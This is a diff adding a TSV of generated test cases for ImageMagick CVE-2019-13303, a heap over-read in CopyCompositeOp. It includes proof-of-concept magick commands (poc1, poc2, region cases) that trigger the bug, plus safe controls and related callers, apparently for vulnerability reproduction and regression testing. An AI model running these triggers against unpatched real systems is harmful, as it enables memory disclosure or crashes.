@@ -1,0 +1,29 @@
+# compchan_cases.tsv : generated cases probing the CompositeImage CopyCompositeOp
+# over-read invariant for imagemagick.cve-2019-13303.
+# Columns: name <TAB> magick-argument-string (the runner appends " null:").
+# The over-read fires when the -layers compare-* transparent-alpha canvas
+# (image_a) has more pixel channels than the source frame (next):
+# GetPixelChannels(image) > GetPixelChannels(source_image), so p[i] with
+# i up to dst-1 reads past the source row of src channels.
+# Families: region (reported Copy over-read via compare-layers), poc (the two
+# dataset commands), equal (channel counts match -> safe), caller (other
+# CopyCompositeOp callers reached from the CLI), sibling (other compose
+# methods / TextureImage).
+region_overlay	"(" magick:rose ")" -region 75x310-64-51 -layers compare-overlay
+region_any	"(" magick:rose ")" -region 75x310-64-51 -layers compare-any
+region_clear	"(" magick:rose ")" -region 75x310-64-51 -layers compare-clear
+region_small	"(" magick:rose ")" -region 10x10-2-2 -layers compare-overlay
+region_alphaoff	"(" magick:rose -alpha off ")" -region 30x30-5-5 -layers compare-overlay
+region_gray	"(" magick:rose -colorspace Gray ")" -region 30x30-5-5 -layers compare-overlay
+poc1	"(" magick:granite +repage ")" "(" magick:rose +repage ")" "(" magick:rose +repage ")" -encoding AdobeStandard -extract 285x52^-70-70 -region 75x310-64-51 -evaluate-sequence Min -layers compare-overlay
+poc2	"(" magick:logo -region 306%-74-69 -lat 886 ")" "(" magick:netscape -level 64 ")" "(" magick:granite -opaque rgb"("12,57,57")" -modulate 94,59,3 -frame 4%-82+23 ")" -comment "B>%C%o" -style Any -layers compare-any
+equal_alphaon	"(" magick:rose -alpha on ")" -region 30x30-5-5 -layers compare-overlay
+equal_plain_overlay	"(" magick:rose ")" -layers compare-overlay
+equal_plain_two_any	"(" magick:rose +repage ")" "(" magick:wizard +repage ")" -layers compare-any
+caller_coalesce	"(" magick:rose -region 30x30-5-5 ")" "(" magick:wizard ")" -coalesce
+caller_merge	"(" magick:rose -region 30x30-5-5 ")" "(" magick:wizard ")" -layers merge
+caller_mosaic	"(" magick:rose -region 30x30-5-5 ")" "(" magick:wizard ")" -layers mosaic
+caller_compare_ae	"(" magick:rose -region 30x30-5-5 ")" "(" magick:rose ")" -compare -metric AE
+sibling_over	"(" magick:rose -alpha on ")" "(" magick:wizard -alpha off ")" -compose Over -composite
+sibling_copy	"(" magick:rose -alpha on ")" "(" magick:wizard -alpha off ")" -compose Copy -composite
+sibling_texture	"(" -size 40x40 xc:white ")" "(" magick:rose ")" -compose Copy -texture
